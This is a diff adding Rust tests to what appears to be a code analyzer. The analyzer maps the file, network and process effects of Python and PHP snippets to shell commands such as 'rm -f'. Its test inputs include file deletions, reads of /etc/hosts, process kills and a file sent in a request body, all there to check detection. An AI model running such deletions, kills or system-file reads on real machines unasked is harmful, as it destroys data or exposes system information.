+    /// An effect whose place the code builds at run time, a read, a request
+    /// whose data is no file it reads, a process it does not number: no
+    /// act, as such a place is no finding of the code's other checks.
+    #[test]
+    fn an_effect_on_a_place_not_written_out_is_no_act() {
+        for (lang, code) in [
+            (Lang::Python, "import os, sys; os.remove(sys.argv[1])"),
+            (Lang::Python, "import os; os.remove(path)"),
+            (Lang::Python, "import os; os.remove(os.path.join(d, 'x'))"),
+            (Lang::Python, "data = open('/etc/hosts').read()"),
+            (Lang::Python, "open('/etc/hosts', 'r')"),
+            (Lang::Python, "open('/etc/hosts', m)"),
+            (
+                Lang::Python,
+                "import requests; requests.post('https://api.example/x', json={'a': 1})",
+            ),
+            (Lang::Python, "import requests; requests.get(url)"),
+            (Lang::Python, "import os; os.kill(pid, 9)"),
+            (Lang::Python, "import os; os.kill(os.getpid(), 9)"),
+            (Lang::Python, "s = 'x'; print(s.upper())"),
+            (Lang::Php, "array_map('unlink', $files);"),
+        ] {
+            let reading = read(lang, code);
+            assert!(reading.acts.is_empty(), "{code}: {:?}", reading.acts);
+        }
+    }
+
+    /// An act only adds: it is no line handed to a process, no line left
+    /// unread, and the name of its call stays in the residue for the other
+    /// checks of the code.
+    #[test]
+    fn an_act_is_no_process_line() {
+        let reading = read(
+            Lang::Python,
+            "import os; os.remove('/tmp/x')\nopen('notes.txt', 'w').write('a')",
+        );
+        assert!(reading.lines.is_empty(), "{:?}", reading.lines);
+        assert!(!reading.unread && !reading.code_unread && !reading.runs_download);
+        assert_eq!(
+            reading.acts,
+            vec![
+                "rm -f /tmp/x".to_owned(),
+                "printf %s a > notes.txt".to_owned()
+            ]
+        );
+        assert!(reading.residue.contains("os.remove"), "{}", reading.residue);
+        let php = read(Lang::Php, "array_map('unlink', $files);");
+        assert!(!php.unread, "an effect handed on by name starts nothing");
+    }
+
+    /// What the writes to an opened file add up to is read up to the size
+    /// of a value, to the byte; past it, the text is not read.
+    #[test]
+    fn a_text_written_through_open_is_read_up_to_the_size_of_a_value() {
+        let half = "a".repeat(MAX_VALUE / 2);
+        let at_size = format!("f = open('/srv/x', 'w')\nf.write('{half}')\nf.write('{half}')");
+        assert_eq!(
+            read(Lang::Python, &at_size).acts,
+            vec![format!("printf %s {} > /srv/x", "a".repeat(MAX_VALUE))]
+        );
+        let past = format!("{at_size}\nf.write('b')");
+        assert_eq!(
+            read(Lang::Python, &past).acts,
+            vec!["printf %s \"$IW_UNREAD\" > /srv/x".to_owned()]
+        );
+    }
+
+    /// Python's paths fold as a shell spells the same place.
+    #[test]
+    fn python_paths_fold_as_a_shell_spells_them() {
+        assert_eq!(
+            joined_path(&[Value::Str("/var".into()), Value::Str("log".into())]),
+            Value::Str("/var/log".into())
+        );
+        assert_eq!(
+            joined_path(&[Value::Str("/var/".into()), Value::Str("/etc".into())]),
+            Value::Str("/etc".into())
+        );
+        assert_eq!(joined_path(&[]), Value::Str(".".into()));
+        assert!(joined_path(&[Value::Unknown, Value::Str("x".into())]).has_unread());
+        assert_eq!(place_word("~/.bashrc"), "~/.bashrc");
+        assert_eq!(place_word("~"), "~");
+        assert_eq!(place_word("/a b"), "'/a b'");
+        assert_eq!(opening_bracket("f(a(b))"), Some(1));
+        assert_eq!(opening_bracket("f(a"), None);
+        assert_eq!(opening_bracket("x)"), None);
+        assert_eq!(
+            sent_file("{'f': open('/etc/x', 'rb')}"),
+            Some("/etc/x".into())
+        );
+        assert_eq!(
+            keyword_value(&[("data", "d"), ("json", "j")], "json"),
+            Some("j")
+        );
+        assert_eq!(keyword_value(&[("data", "d")], "json"), None);
     }
 
     #[test]
